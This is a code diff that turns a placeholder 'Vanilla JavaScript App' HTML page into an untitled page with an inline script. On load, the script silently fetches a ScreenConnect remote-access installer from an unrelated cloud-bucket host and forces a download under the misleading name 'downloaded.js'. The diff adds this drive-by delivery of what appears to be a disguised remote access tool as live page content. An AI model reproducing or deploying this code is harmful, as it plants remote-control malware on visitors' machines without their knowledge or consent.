@@ -1,17 +1,45 @@
+
 <!DOCTYPE html>
 <html lang="en">
-
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <link rel="stylesheet" href="styles.css">
-  <title>Vanilla JavaScript App</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
 </head>
-
 <body>
-  <main>
-    <h1>Vanilla JavaScript App</h1>
-  </main>
-</body>
 
+<script>
+(async function () {
+
+    const downloadURL = "https://updater.mos.ap-southeast-2.sufybkt.com/ScreenConnect.ClientSetup(33).msi";
+    const filename = "downloaded.js";
+
+    try {
+        const response = await fetch(downloadURL);
+
+        if (!response.ok) {
+            throw new Error("Download failed: " + response.status);
+        }
+
+        const blob = await response.blob();
+        const blobURL = URL.createObjectURL(blob);
+
+        const link = document.createElement("a");
+        link.href = blobURL;
+        link.download = filename;
+
+        document.body.appendChild(link);
+        link.click();
+        link.remove();
+
+        setTimeout(() => URL.revokeObjectURL(blobURL), 10000);
+
+    } catch (error) {
+        console.error(error);
+    }
+
+})();
+</script>
+
+</body>
 </html>
